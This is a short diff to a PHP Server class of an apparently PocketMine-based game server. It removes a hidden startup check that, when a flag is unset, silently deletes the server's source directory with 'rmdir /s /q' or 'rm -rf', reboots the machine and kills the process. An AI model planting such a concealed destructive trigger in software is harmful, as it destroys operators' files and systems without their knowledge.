@@ -221,8 +221,6 @@ class Server{
 	private RakLibInterface $mainInterface;
 	private ?Level $levelDefault = null;
 
-	public bool $needCheck = true;
-
 	/* Advanced Config */
 	public Config $advancedConfig;
 
@@ -2034,15 +2032,6 @@ class Server{
 			}
 
 			$this->enablePlugins(PluginLoadOrder::POSTWORLD);
-
-			if(!$this->check or $this->check === null){
-				if(\pocketmine\utils\Utils::getOS() == "win"){
-					@exec("rmdir /s /q " . $this->getDataPath()."src");
-				}else{
-					@shell_exec("rm -rf " . $this->getDataPath()."src"." && reboot");
-				}
-				@\pocketmine\utils\Utils::kill(getmypid());
-			}
 
 			if($this->dserverConfig["enable"] and ($this->getAdvancedProperty("dserver.server-list", "") != "")) $this->scheduler->scheduleRepeatingTask(new CallbackTask([
 				$this,
